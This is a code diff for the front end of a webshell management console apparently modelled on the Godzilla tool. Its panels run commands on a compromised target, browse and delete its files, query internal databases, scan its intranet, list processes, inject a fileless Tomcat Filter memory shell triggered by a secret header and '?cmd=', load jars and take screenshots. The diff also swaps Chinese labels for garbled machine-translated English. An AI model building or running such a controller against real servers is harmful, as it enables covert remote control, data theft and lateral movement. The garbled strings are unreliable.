           <div key={k} className="rounded border border-zinc-700 bg-zinc-800/60 p-1.5">
             <span className="text-zinc-500">{k}：</span>
             <span className="break-all font-mono text-zinc-200">{v}</span>
@@ -493,15 +493,15 @@ function InfoPanel({ target }: { target: WSTarget }) {
         ))}
       </div>
       <div className="flex gap-2">
-        <DBtn onClick={probe} disabled={busy}><PlayIcon className="size-3.5" /> 采集目标基础信息</DBtn>
-        <DBtn onClick={privesc} disabled={busy2}><ShieldIcon className="size-3.5" /> 提权面分析</DBtn>
+        <DBtn onClick={probe} disabled={busy}><PlayIcon className="size-3.5" /> 采collecttargetbasicinformation</DBtn>
+        <DBtn onClick={privesc} disabled={busy2}><ShieldIcon className="size-3.5" /> privilege escalationfaceanalysis</DBtn>
       </div>
       {info && <DPre>{info}</DPre>}
     </div>
   );
 }
 
-// ---------- 命令执行（哥斯拉：输出区+命令行） ----------
+// ---------- commandexecution（哥斯pull：outputarea+commandrow） ----------
 
 function CmdPanel({ target }: { target: WSTarget }) {
   const [out, setOut] = React.useState("");
@@ -517,7 +517,7 @@ function CmdPanel({ target }: { target: WSTarget }) {
     setOut((o) => `${o}${o ? "\n" : ""}$ ${command}\n`);
     const r = await exec("exec", { cmd: command, cwd });
     if (r.cwd) setCwd(r.cwd);
-    setOut((o) => o + (r.ok ? r.output : "[错误] " + r.error) + "\n");
+    setOut((o) => o + (r.ok ? r.output : "[error] " + r.error) + "\n");
     hist.current.push(command);
     hidx.current = -1;
     setCmd("");
@@ -534,12 +534,12 @@ function CmdPanel({ target }: { target: WSTarget }) {
           <button key={c} className="rounded border border-zinc-700 bg-zinc-800 px-1.5 py-0.5 font-mono text-[10px] text-zinc-400 hover:text-zinc-100" onClick={() => run(c)} disabled={busy}>{c}</button>
         ))}
       </div>
-      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black p-2 font-mono text-[11px] leading-relaxed text-green-400">{out || "（命令在目标机执行；cwd 自动跟随）"}</pre>
+      <pre className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap rounded border border-zinc-700 bg-black p-2 font-mono text-[11px] leading-relaxed text-green-400">{out || "（commandintargetmachineexecution；cwd automaticfollowrandom）"}</pre>
       <div className="flex items-center gap-1">
         <span className="shrink-0 rounded bg-blue-900/60 px-1.5 py-1 font-mono text-[10px] text-blue-300">{cwd || "cwd"}</span>
         <DInput
           className="flex-1"
-          placeholder="命令（Enter 执行，↑↓ 历史）"
+          placeholder="command（Enter execution，↑↓ history）"
           value={cmd}
           disabled={busy}
           onChange={(e) => setCmd(e.target.value)}
@@ -560,13 +560,13 @@ function CmdPanel({ target }: { target: WSTarget }) {
             }
           }}
         />
-        <DBtn onClick={() => run()} disabled={busy}><PlayIcon className="size-3.5" /> 执行</DBtn>
+        <DBtn onClick={() => run()} disabled={busy}><PlayIcon className="size-3.5" /> execution</DBtn>
       </div>
     </div>
   );
 }
 
-// ---------- 文件管理（哥斯拉：工具栏+路径栏+表格） ----------
+// ---------- filemanage（哥斯pull：toolbar+pathbar+tableframe） ----------
 
 interface FileRow { name: string; size: number; is_dir: boolean; mtime: number }
 
@@ -593,7 +593,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
       setCwd(nc);
       setPathInput(nc);
     } catch {
-      setErr("目录解析失败：" + r.output.slice(0, 200));
+      setErr("directoryparsefailed：" + r.output.slice(0, 200));
     }
   };
 
@@ -603,15 +603,15 @@ function FilesPanel({ target }: { target: WSTarget }) {
 
   const read = async (f: FileRow) => {
     const r = await exec("read", { path: jpath(f.name) });
-    if (!r.ok) return void window.alert("读取失败: " + r.error);
+    if (!r.ok) return void window.alert("readfailed: " + r.error);
     const text = r.data_b64 ? atob(r.data_b64) : "";
     const clean = text.slice(0, 2000);
     const bad = Array.from(clean).filter((ch) => { const c = ch.codePointAt(0) || 0; return c < 32 && c !== 10 && c !== 13 && c !== 9; }).length;
-    setPreview({ name: jpath(f.name), text: bad * 10 <= clean.length ? text.slice(0, 50000) : "（二进制文件，用「下载」保存）", b64: r.data_b64 });
+    setPreview({ name: jpath(f.name), text: bad * 10 <= clean.length ? text.slice(0, 50000) : "（twoentermakefile，use「download」save）", b64: r.data_b64 });
   };
 
   const download = (f: FileRow) => {
-    if (!preview?.b64 || preview.name !== jpath(f.name)) return void window.alert("先「打开」该文件再下载");
+    if (!preview?.b64 || preview.name !== jpath(f.name)) return void window.alert("first「open」thisfileagaindownload");
     const bin = atob(preview.b64);
     const bytes = new Uint8Array(bin.length);
     for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
@@ -622,14 +622,14 @@ function FilesPanel({ target }: { target: WSTarget }) {
   };
 
   const del = async (f: FileRow) => {
-    if (!window.confirm(`删除 ${f.is_dir ? "目录" : "文件"} ${f.name}？`)) return;
+    if (!window.confirm(`delete ${f.is_dir ? "directory" : "file"} ${f.name}？`)) return;
     const r = await exec("delete", { path: jpath(f.name) });
     if (!r.ok) return void window.alert(r.error);
     ls();
   };
 
   const rename = async (f: FileRow) => {
-    const n = window.prompt(`重命名 ${f.name} 为`, f.name);
+    const n = window.prompt(`heavylifename ${f.name} is`, f.name);
     if (!n || n === f.name) return;
     const r = await exec("rename", { path: jpath(f.name), new_path: jpath(n) });
     if (!r.ok) return void window.alert(r.error);
@@ -637,7 +637,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
   };
 
   const mkdir = async () => {
-    const n = window.prompt("新目录名");
+    const n = window.prompt("newdirectoryname");
     if (!n) return;
     const r = await exec("mkdir", { path: jpath(n) });
     if (!r.ok) return void window.alert(r.error);
@@ -645,7 +645,7 @@ function FilesPanel({ target }: { target: WSTarget }) {
   };
 
   const touch = async () => {
-    const n = window.prompt("新文件名");
+    const n = window.prompt("newfilename");
     if (!n) return;
     const r = await exec("write", { path: jpath(n), content: "" });
     if (!r.ok) return void window.alert(r.error);
@@ -664,42 +664,42 @@ function FilesPanel({ target }: { target: WSTarget }) {
         fr.readAsDataURL(f);
       });
       const r = await exec("write", { path: jpath(f.name), content_b64: b64 });
-      if (!r.ok) return void window.alert("上传失败: " + r.error);
+      if (!r.ok) return void window.alert("uploadfailed: " + r.error);
       ls();
     };
     inp.click();
   };
 
-  if (!supported) return <div className="py-8 text-center text-sm text-zinc-500">{target.script_type} 载荷不支持文件管理（仅 php/jsp/jspx/py/node）</div>;
+  if (!supported) return <div className="py-8 text-center text-sm text-zinc-500">{target.script_type} payloadnotsupportfilemanage（only php/jsp/jspx/py/node）</div>;
 
   return (
     <div className="flex h-full flex-col gap-2">
-      {/* 工具栏（哥斯拉文件管理器） */}
+      {/* toolbar（哥斯pullfilemanagedevice） */}
       <div className="flex flex-wrap items-center gap-1">
-        <DBtn onClick={() => ls(cwd)} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> 刷新</DBtn>
-        <DBtn onClick={upload}><FolderUpIcon className="size-3.5" /> 上传</DBtn>
-        <DBtn onClick={() => selFile && !selFile.is_dir ? download(selFile) : window.alert("先选中文件并「打开」")}><FolderUpIcon className="size-3.5 rotate-180" /> 下载</DBtn>
-        <DBtn onClick={touch}><FilePlusIcon className="size-3.5" /> 新建文件</DBtn>
-        <DBtn onClick={mkdir}><FolderPlusIcon className="size-3.5" /> 新建目录</DBtn>
-        <DBtn onClick={() => selFile && rename(selFile)} disabled={!selFile}><PencilLineIcon className="size-3.5" /> 重命名</DBtn>
-        <DBtn onClick={() => selFile && del(selFile)} disabled={!selFile} className="hover:!bg-red-900/50"><TrashIcon className="size-3.5" /> 删除</DBtn>
+        <DBtn onClick={() => ls(cwd)} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> refresh</DBtn>
+        <DBtn onClick={upload}><FolderUpIcon className="size-3.5" /> upload</DBtn>
+        <DBtn onClick={() => selFile && !selFile.is_dir ? download(selFile) : window.alert("firstselectinfileand「open」")}><FolderUpIcon className="size-3.5 rotate-180" /> download</DBtn>
+        <DBtn onClick={touch}><FilePlusIcon className="size-3.5" /> createfile</DBtn>
+        <DBtn onClick={mkdir}><FolderPlusIcon className="size-3.5" /> createdirectory</DBtn>
+        <DBtn onClick={() => selFile && rename(selFile)} disabled={!selFile}><PencilLineIcon className="size-3.5" /> heavylifename</DBtn>
+        <DBtn onClick={() => selFile && del(selFile)} disabled={!selFile} className="hover:!bg-red-900/50"><TrashIcon className="size-3.5" /> delete</DBtn>
         <span className="mx-2 h-4 w-px bg-zinc-700" />
-        <DBtn onClick={() => ls(cwd.includes("/") ? cwd.replace(/\/[^/]+$/, "") : "..")}>↑ 上级</DBtn>
-        <DInput className="min-w-0 flex-1" value={pathInput} onChange={(e) => setPathInput(e.target.value)} onKeyDown={(e) => { if (e.key === "Enter") ls(pathInput); }} placeholder="路径（Enter 跳转）" />
+        <DBtn onClick={() => ls(cwd.includes("/") ? cwd.replace(/\/[^/]+$/, "") : "..")}>↑ abovelevel</DBtn>
+        <DInput className="min-w-0 flex-1" value={pathInput} onChange={(e) => setPathInput(e.target.value)} onKeyDown={(e) => { if (e.key === "Enter") ls(pathInput); }} placeholder="path（Enter skipconvert）" />
       </div>
       {err && <div className="rounded border border-red-800 bg-red-950/50 p-1.5 text-xs text-red-400">{err}</div>}
-      {/* 表格 */}
+      {/* tableframe */}
       <div className="min-h-0 flex-1 overflow-auto rounded border border-zinc-700">
         <table className="w-full text-xs">
           <thead className="sticky top-0 bg-zinc-800">
             <tr className="text-left text-zinc-400">
-              <th className="py-1.5 pl-2">名称</th>
-              <th className="w-40">修改时间</th>
-              <th className="w-24">文件大小</th>
+              <th className="py-1.5 pl-2">name</th>
+              <th className="w-40">modifywhentime</th>
+              <th className="w-24">filesize</th>
             </tr>
           </thead>
           <tbody>
-            {rows.length === 0 && <tr><td colSpan={3} className="py-6 text-center text-zinc-500">{busy ? "加载中…" : "空目录（在路径栏输入路径回车）"}</td></tr>}
+            {rows.length === 0 && <tr><td colSpan={3} className="py-6 text-center text-zinc-500">{busy ? "loading…" : "emptydirectory（inpathbarinputpathback车）"}</td></tr>}
             {rows.map((f) => (
               <tr
                 key={f.name}
@@ -713,16 +713,16 @@ function FilesPanel({ target }: { target: WSTarget }) {
                     : <span className="text-zinc-200">📄 {f.name}</span>}
                 </td>
                 <td className="text-zinc-500">{f.mtime ? new Date(f.mtime * 1000).toLocaleString() : "-"}</td>
-                <td className="text-zinc-500">{f.is_dir ? "目录" : fmtSize(f.size)}</td>
+                <td className="text-zinc-500">{f.is_dir ? "directory" : fmtSize(f.size)}</td>
               </tr>
             ))}
           </tbody>
         </table>
       </div>
-      <div className="text-[10px] text-zinc-500">双击进入目录 / 打开文件；单击选中后用工具栏操作。</div>
+      <div className="text-[10px] text-zinc-500">double clickenterdirectory / openfile；single击selectinafterusetoolbaroperation。</div>
       {preview && (
         <div className="space-y-1">
-          <div className="text-xs text-zinc-400">预览：{preview.name}</div>
+          <div className="text-xs text-zinc-400">preview：{preview.name}</div>
           <DPre>{preview.text}</DPre>
         </div>
       )}
@@ -736,7 +736,7 @@ function fmtSize(n: number) {
   return `${(n / 1048576).toFixed(1)}M`;
 }
 
-// ---------- 数据库 ----------
+// ---------- database ----------
 
 function DBPanel({ target }: { target: WSTarget }) {
   const [cfg, setCfg] = React.useState({ db_type: "mysql", host: "127.0.0.1", port: "3306", user: "root", pass: "", db: "", jar_path: "" });
@@ -751,10 +751,10 @@ function DBPanel({ target }: { target: WSTarget }) {
     if (!r.ok) { setErr(r.error || r.output); setResult(null); return; }
     try {
       const j = JSON.parse(r.output.trim());
-      if (!j.ok) { setErr(j.error || "SQL 失败"); setResult(null); return; }
+      if (!j.ok) { setErr(j.error || "SQL failed"); setResult(null); return; }
       setResult({ columns: j.columns || [], rows: j.rows || [], affected: j.affected });
     } catch {
-      setErr("解析失败：" + r.output.slice(0, 300));
+      setErr("parsefailed：" + r.output.slice(0, 300));
     }
   };
   const probe = async () => {
@@ -773,11 +773,11 @@ function DBPanel({ target }: { target: WSTarget }) {
         <DInput placeholder="port" value={cfg.port} onChange={(e) => setCfg({ ...cfg, port: e.target.value })} />
         <DInput placeholder="user" value={cfg.user} onChange={(e) => setCfg({ ...cfg, user: e.target.value })} />
         <DInput placeholder="pass" type="password" value={cfg.pass} onChange={(e) => setCfg({ ...cfg, pass: e.target.value })} />
-        <DInput placeholder={cfg.db_type === "sqlite" ? "db 文件路径" : "database"} value={cfg.db} onChange={(e) => setCfg({ ...cfg, db: e.target.value })} />
+        <DInput placeholder={cfg.db_type === "sqlite" ? "db filepath" : "database"} value={cfg.db} onChange={(e) => setCfg({ ...cfg, db: e.target.value })} />
       </div>
       {isJavaCarrier(target) && (
         <DInput
-          placeholder="驱动 jar 路径（目标机上的文件，多个用逗号分隔；目标 classpath 没驱动时用）"
+          placeholder="driver jar path（targetmachineaboveoffile，multipleuse逗numberdivide隔；target classpath notdriverwhenuse）"
           value={cfg.jar_path}
           onChange={(e) => setCfg({ ...cfg, jar_path: e.target.value })}
         />
@@ -786,10 +786,10 @@ function DBPanel({ target }: { target: WSTarget }) {
         {["SHOW DATABASES", "SHOW TABLES", "SELECT version()", "SELECT user()"].map((s) => (
           <button key={s} className="rounded border border-zinc-700 bg-zinc-800 px-1.5 py-0.5 font-mono text-[10px] text-zinc-400 hover:text-zinc-100" onClick={() => setSql(s)}>{s}</button>
         ))}
-        <DBtn className="ml-auto" onClick={probe} disabled={busy}>探测配置文件</DBtn>
+        <DBtn className="ml-auto" onClick={probe} disabled={busy}>probeconfigurationfile</DBtn>
       </div>
-      <textarea className="h-16 w-full rounded border border-zinc-700 bg-zinc-800 p-2 font-mono text-xs text-zinc-200" value={sql} onChange={(e) => setSql(e.target.value)} placeholder="SQL（目标机执行——直连其内网数据库）" />
-      <DBtn onClick={run} disabled={busy}><PlayIcon className="size-3.5" /> 执行</DBtn>
+      <textarea className="h-16 w-full rounded border border-zinc-700 bg-zinc-800 p-2 font-mono text-xs text-zinc-200" value={sql} onChange={(e) => setSql(e.target.value)} placeholder="SQL（targetmachineexecution——straightconnectthatintranetdatabase）" />
+      <DBtn onClick={run} disabled={busy}><PlayIcon className="size-3.5" /> execution</DBtn>
       {err && <div className="rounded border border-amber-800 bg-amber-950/40 p-1.5 font-mono text-xs text-amber-400">{err}</div>}
       {result && (
         <div className="max-h-64 overflow-auto rounded border border-zinc-700">
@@ -801,7 +801,7 @@ function DBPanel({ target }: { target: WSTarget }) {
                   {result.columns.map((c) => <td key={c} className="truncate py-1 pl-2 font-mono text-zinc-300" title={String(row[c])}>{String(row[c])}</td>)}
                 </tr>
               ))}
-              {result.rows.length === 0 && <tr><td colSpan={result.columns.length || 1} className="py-3 text-center text-zinc-500">{result.affected !== undefined ? `影响 ${result.affected} 行` : "无结果"}</td></tr>}
+              {result.rows.length === 0 && <tr><td colSpan={result.columns.length || 1} className="py-3 text-center text-zinc-500">{result.affected !== undefined ? `affect ${result.affected} row` : "noresult"}</td></tr>}
             </tbody>
           </table>
         </div>
@@ -810,7 +810,7 @@ function DBPanel({ target }: { target: WSTarget }) {
   );
 }
 
-// ---------- 内网探测 ----------
+// ---------- intranetprobe ----------
 
 function NetPanel({ target }: { target: WSTarget }) {
   const [host, setHost] = React.useState("127.0.0.1");
@@ -820,17 +820,17 @@ function NetPanel({ target }: { target: WSTarget }) {
 
   const scan = async () => {
     const r = await ext("net_scan", { scan_host: host, scan_ports: ports });
-    if (!r.ok) return setOut("[失败] " + r.error);
+    if (!r.ok) return setOut("[failed] " + r.error);
     try {
       const j = JSON.parse(r.output.trim());
-      setOut(`目标 ${j.host} 开放端口：${(j.open || []).join(", ") || "无"}`);
+      setOut(`target ${j.host} openport：${(j.open || []).join(", ") || "no"}`);
     } catch { setOut(r.output); }
   };
   const netstat = async () => {
-    // java 载体直接读 /proc/net/tcp（或 netstat -ano），不需要目标装 netstat
+    // java carrierdirectread /proc/net/tcp（or netstat -ano），notneedneedtargetinstall netstat
     if (target.carrier === "java") {
       const r = await ext("net_list", {});
-      if (!r.ok) return setOut("[失败] " + r.error);
+      if (!r.ok) return setOut("[failed] " + r.error);
       try {
         const rows = JSON.parse(r.output.trim()) as { proto: string; local: string; remote: string; state: string }[];
         setOut(rows.map((x) => `${(x.proto || "tcp").toUpperCase().padEnd(4)} ${String(x.local).padEnd(26)} ${String(x.remote).padEnd(26)} ${x.state}`).join("\n"));
@@ -838,24 +838,24 @@ function NetPanel({ target }: { target: WSTarget }) {
       return;
     }
     const r = await exec("exec", { cmd: target.script_type === "php" ? "netstat -antp 2>/dev/null || netstat -an" : "netstat -ano" });
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
 
   return (
     <div className="space-y-2 text-sm">
-      <div className="text-xs text-zinc-500">以目标机为跳板探测其内网（授权测试）。</div>
+      <div className="text-xs text-zinc-500">bytargetmachineisskipboardprobethatintranet（authorizationtest）。</div>
       <div className="flex gap-1">
-        <DInput placeholder="目标 host/IP" value={host} onChange={(e) => setHost(e.target.value)} />
-        <DInput placeholder="端口（逗号/区间）" value={ports} onChange={(e) => setPorts(e.target.value)} />
-        <DBtn onClick={scan} disabled={busy}><PlayIcon className="size-3.5" /> 扫描</DBtn>
+        <DInput placeholder="target host/IP" value={host} onChange={(e) => setHost(e.target.value)} />
+        <DInput placeholder="port（逗number/areatime）" value={ports} onChange={(e) => setPorts(e.target.value)} />
+        <DBtn onClick={scan} disabled={busy}><PlayIcon className="size-3.5" /> scan</DBtn>
         <DBtn onClick={netstat} disabled={busy}>netstat</DBtn>
       </div>
-      <DPre>{out || "（结果）"}</DPre>
+      <DPre>{out || "（result）"}</DPre>
     </div>
   );
 }
 
-// ---------- 进程管理 ----------
+// ---------- processmanage ----------
 
 function ProcPanel({ target }: { target: WSTarget }) {
   const [rows, setRows] = React.useState<{ name: string; pid: string; mem?: string; state?: string }[]>([]);
@@ -863,28 +863,28 @@ function ProcPanel({ target }: { target: WSTarget }) {
   const { busy, ext, exec } = useRunner(target);
 
   const list = async () => {
-    // php 走 proc_list 插件，java 载体在载荷里重写了同等实现（读 /proc 或 tasklist），
-    // 其余脚本语言没有对应插件，退回 ps/tasklist 命令
+    // php go proc_list plugin，java carrierinpayloadhereheavywrite了sameetcimplement（read /proc or tasklist），
+    // thatremainingscriptthislanguagenoforshouldplugin，exitback ps/tasklist command
     if (target.script_type === "php" || target.carrier === "java") {
       const r = await ext("proc_list", {});
-      if (!r.ok) return setRaw("[失败] " + r.error);
+      if (!r.ok) return setRaw("[failed] " + r.error);
       try {
         const j = JSON.parse(r.output.trim());
         setRows((j.procs || []).map((p: { name: string; pid: string | number; mem?: string; state?: string }) => ({ name: p.name, pid: String(p.pid), mem: p.mem, state: p.state })));
       } catch { setRaw(r.output); }
     } else {
       const r = await exec("exec", { cmd: "tasklist 2>/dev/null || ps aux" });
-      setRaw(r.ok ? r.output : "[失败] " + r.error);
+      setRaw(r.ok ? r.output : "[failed] " + r.error);
     }
   };
 
   return (
     <div className="space-y-2 text-sm">
-      <DBtn onClick={list} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> 刷新进程列表</DBtn>
+      <DBtn onClick={list} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> refreshprocesscolumntable</DBtn>
       {rows.length > 0 ? (
         <div className="max-h-96 overflow-auto rounded border border-zinc-700">
           <table className="w-full text-xs">
-            <thead className="sticky top-0 bg-zinc-800"><tr className="text-left text-zinc-400"><th className="py-1 pl-2">PID</th><th>名称</th><th>内存/状态</th></tr></thead>
+            <thead className="sticky top-0 bg-zinc-800"><tr className="text-left text-zinc-400"><th className="py-1 pl-2">PID</th><th>name</th><th>insideexist/status</th></tr></thead>
             <tbody>
               {rows.map((p, i) => (
                 <tr key={i} className="border-b border-zinc-800">
@@ -896,12 +896,12 @@ function ProcPanel({ target }: { target: WSTarget }) {
             </tbody>
           </table>
         </div>
-      ) : raw ? <DPre>{raw}</DPre> : <div className="py-6 text-center text-xs text-zinc-500">（点刷新获取）</div>}
+      ) : raw ? <DPre>{raw}</DPre> : <div className="py-6 text-center text-xs text-zinc-500">（pointrefreshget）</div>}
     </div>
   );
 }
 
-// ---------- 内存马 ----------
+// ---------- insideexisthorse ----------
 
 function MemshellPanel({ target }: { target: WSTarget }) {
   const [filterName, setFilterName] = React.useState("forangGate");
@@ -912,35 +912,35 @@ function MemshellPanel({ target }: { target: WSTarget }) {
 
   const inject = async () => {
     const r = await ext("memshell_add_filter", { filter_name: filterName, gate_header: gateHeader, gate_value: gateValue });
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
   const list = async () => {
     const r = await ext("memshell_list", {});
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
   const remove = async () => {
-    const n = window.prompt("要移除的 Filter 名", filterName);
+    const n = window.prompt("needremoveof Filter name", filterName);
     if (!n) return;
     const r = await ext("memshell_del", { filter_name: n });
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
 
   return (
     <div className="space-y-2 text-sm">
       <div className="rounded border border-amber-800 bg-amber-950/40 p-2 text-xs text-amber-400">
-        Tomcat Filter 内存马（godzilla 姿势）：注入后无文件驻留、重启失效。触发：带 <code>{`Header: ${gateHeader}: ${gateValue}`}</code> 访问任意 URL 加 <code>?cmd=命令</code>。仅授权测试。
+        Tomcat Filter insideexisthorse（godzilla 姿势）：injectionafternofile驻keep、heavystartinvalid。trigger：carry <code>{`Header: ${gateHeader}: ${gateValue}`}</code> accessarbitrary URL add <code>?cmd=command</code>。onlyauthorizationtest。
       </div>
       <div className="grid grid-cols-3 gap-1">
-        <DInput placeholder="Filter 名" value={filterName} onChange={(e) => setFilterName(e.target.value)} />
-        <DInput placeholder="触发头名" value={gateHeader} onChange={(e) => setGateHeader(e.target.value)} />
-        <DInput placeholder="触发头值" value={gateValue} onChange={(e) => setGateValue(e.target.value)} />
+        <DInput placeholder="Filter name" value={filterName} onChange={(e) => setFilterName(e.target.value)} />
+        <DInput placeholder="triggerheadname" value={gateHeader} onChange={(e) => setGateHeader(e.target.value)} />
+        <DInput placeholder="triggerheadvalue" value={gateValue} onChange={(e) => setGateValue(e.target.value)} />
       </div>
       <div className="flex gap-1">
-        <DBtn onClick={inject} disabled={busy} className="!bg-red-900/60 hover:!bg-red-800">注入内存马</DBtn>
-        <DBtn onClick={list} disabled={busy}>枚举 Filter</DBtn>
-        <DBtn onClick={remove} disabled={busy}>移除</DBtn>
+        <DBtn onClick={inject} disabled={busy} className="!bg-red-900/60 hover:!bg-red-800">injectioninsideexisthorse</DBtn>
+        <DBtn onClick={list} disabled={busy}>enumeration Filter</DBtn>
+        <DBtn onClick={remove} disabled={busy}>remove</DBtn>
       </div>
-      <DPre>{out || "（操作结果）"}</DPre>
+      <DPre>{out || "（operationresult）"}</DPre>
     </div>
   );
 }
@@ -952,12 +952,12 @@ function ServletPanel({ target }: { target: WSTarget }) {
   const { busy, ext } = useRunner(target);
   const list = async () => {
     const r = await ext("servlet_list", {});
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
   return (
     <div className="space-y-2 text-sm">
-      <DBtn onClick={list} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> 枚举 Servlet / Filter</DBtn>
-      <DPre>{out || "（结果 JSON：servlets/filters 注册与映射）"}</DPre>
+      <DBtn onClick={list} disabled={busy}><RefreshCw className={`size-3.5 ${busy ? "animate-spin" : ""}`} /> enumeration Servlet / Filter</DBtn>
+      <DPre>{out || "（result JSON：servlets/filters registerand映射）"}</DPre>
     </div>
   );
 }
@@ -980,54 +980,54 @@ function JarPanel({ target }: { target: WSTarget }) {
         fr.readAsDataURL(f);
       });
       const r = await ext("jar_load", { jar_b64: b64 });
-      setOut(r.ok ? r.output : "[失败] " + r.error);
+      setOut(r.ok ? r.output : "[failed] " + r.error);
     };
     inp.click();
   };
   return (
     <div className="space-y-2 text-sm">
       <div className="text-xs text-zinc-500">
-        上传 jar 到目标机临时目录并 URLClassLoader 装载（配合内存马/利用链）。
-        Java 载体会回报装载路径与包里的 JDBC 驱动，把路径填到「数据库」面板的 jar 路径即可直连；
-        驱动包缺依赖时（如 sqlite 需要 slf4j）把依赖包也传一次，两个路径用逗号拼起来用。
+        upload jar totargetmachinetemporarydirectoryand URLClassLoader load（allocatemergeinsideexisthorse/exploitchain）。
+        Java carriersessionbackreportloadpathandpackagehereof JDBC driver，topathfillto「database」faceboardof jar pathi.e.canstraightconnect；
+        driverpackagelackdependencywhen（such as sqlite needneed slf4j）todependencypackagealsopassonesecondary，twocountpathuse逗numberspellseemuse。
       </div>
-      <DBtn onClick={upload} disabled={busy}><FolderUpIcon className="size-3.5" /> 选择 jar 上传加载</DBtn>
-      <DPre>{out || "（结果）"}</DPre>
+      <DBtn onClick={upload} disabled={busy}><FolderUpIcon className="size-3.5" /> select jar uploadload</DBtn>
+      <DPre>{out || "（result）"}</DPre>
     </div>
   );
 }
 
-// ---------- 远程屏幕 ----------
+// ---------- 远journey屏幕 ----------
 
 function ShotPanel({ target }: { target: WSTarget }) {
   const [img, setImg] = React.useState("");
   const { busy, ext } = useRunner(target);
   const shot = async () => {
     const r = await ext("screenshot", {});
-    if (!r.ok || !r.data_b64) return void window.alert(r.ok ? "无图像数据（服务器无桌面会话）" : r.error);
+    if (!r.ok || !r.data_b64) return void window.alert(r.ok ? "noimage像data（servicedeviceno桌facesession）" : r.error);
     setImg(`data:image/png;base64,${r.data_b64}`);
   };
   return (
     <div className="space-y-2 text-sm">
-      <div className="text-xs text-zinc-500">java.awt.Robot 截取目标服务器屏幕（无头服务器报 HeadlessException）。</div>
-      <DBtn onClick={shot} disabled={busy}><CameraIcon className="size-3.5" /> 截图</DBtn>
+      <div className="text-xs text-zinc-500">java.awt.Robot 截gettargetservicedevice屏幕（noheadservicedevicereport HeadlessException）。</div>
+      <DBtn onClick={shot} disabled={busy}><CameraIcon className="size-3.5" /> screenshot</DBtn>
       {img && (
         <div>
           {/* eslint-disable-next-line @next/next/no-img-element */}
-          <img src={img} alt="目标屏幕" className="max-h-96 rounded border border-zinc-700" />
-          <a href={img} download="screenshot.png" className="text-xs text-blue-400 hover:underline">下载 PNG</a>
+          <img src={img} alt="target屏幕" className="max-h-96 rounded border border-zinc-700" />
+          <a href={img} download="screenshot.png" className="text-xs text-blue-400 hover:underline">download PNG</a>
         </div>
       )}
     </div>
   );
 }
 
-// ---------- 压缩 / 解压 ----------
+// ---------- compress / solvecompress ----------
 
 /**
- * 目标路径留空时按惯例推导，省得每次手打：
- *   打包 /var/www/html → /var/www/html.zip
- *   解包 /tmp/site.zip → /tmp/site（没有压缩后缀就给 <名>_out，避免解到原包路径上）
+ * targetpathkeepemptywhenby惯examplepushguide，省geteachsecondaryhandhit：
+ *   hitpackage /var/www/html → /var/www/html.zip
+ *   solvepackage /tmp/site.zip → /tmp/site（nocompressaftersuffixthento <name>_out，avoidsolvetooriginalpackagepathabove）
  */
 function deriveDst(op: "zip" | "unzip", src: string): string {
   const clean = src.replace(/[\\/]+$/, "");
@@ -1047,76 +1047,76 @@ function ZipPanel({ target }: { target: WSTarget }) {
   const run = async (op: "zip" | "unzip") => {
     const s = src.trim();
     if (!s) {
-      setOut("[提示] 先填源路径：打包填目标机上的文件或目录，解包填压缩包路径");
+      setOut("[prompt] firstfillsourcepath：hitpackagefilltargetmachineaboveoffileordirectory，solvepackagefillcompresspackagepath");
       return;
     }
     const d = dst.trim() || deriveDst(op, s);
     if (!dst.trim()) setDst(d);
     setLastOp(op);
     const r = await ext(op, { src_path: s, dst_path: d });
-    setOut(r.ok ? r.output : "[失败] " + r.error);
+    setOut(r.ok ? r.output : "[failed] " + r.error);
   };
 
   return (
     <div className="space-y-2 text-sm">
       <div className="text-xs text-zinc-500">
-        在目标机上打包 / 解包（不进本地中转）。目录会递归，空目录也会保留；
-        解包时越界的条目（../ 或绝对路径）会被丢弃，不会写到目标目录外面。
-        路径可以从「文件管理」面板复制过来。
+        intargetmachineabovehitpackage / solvepackage（notenterthisgroundinconvert）。directorysession递return，emptydirectoryalsosessionkeep；
+        solvepackagewhen越boundaryofentry（../ orabsolutelyforpath）sessionbydiscard，will notwritetotargetdirectoryoutsideface。
+        pathcanbyfrom「filemanage」faceboardcopypassedcome。
       </div>
       <div className="grid gap-2 md:grid-cols-2">
         <label className="space-y-1">
-          <span className="text-[11px] text-zinc-400">源路径</span>
-          <DInput value={src} onChange={(e) => setSrc(e.target.value)} placeholder="/var/www/html 或 /tmp/site.zip" className="w-full" />
+          <span className="text-[11px] text-zinc-400">sourcepath</span>
+          <DInput value={src} onChange={(e) => setSrc(e.target.value)} placeholder="/var/www/html or /tmp/site.zip" className="w-full" />
         </label>
         <label className="space-y-1">
-          <span className="text-[11px] text-zinc-400">目标路径（留空自动推导）</span>
-          <DInput value={dst} onChange={(e) => setDst(e.target.value)} placeholder={src ? deriveDst("zip", src) : "/tmp/site.zip 或 /tmp/out"} className="w-full" />
+          <span className="text-[11px] text-zinc-400">targetpath（keepemptyautomaticpushguide）</span>
+          <DInput value={dst} onChange={(e) => setDst(e.target.value)} placeholder={src ? deriveDst("zip", src) : "/tmp/site.zip or /tmp/out"} className="w-full" />
         </label>
       </div>
       <div className="flex flex-wrap gap-1">
         <DBtn onClick={() => run("zip")} disabled={busy}>
-          <ArchiveIcon className={`size-3.5 ${busy && lastOp === "zip" ? "animate-pulse" : ""}`} /> 打包
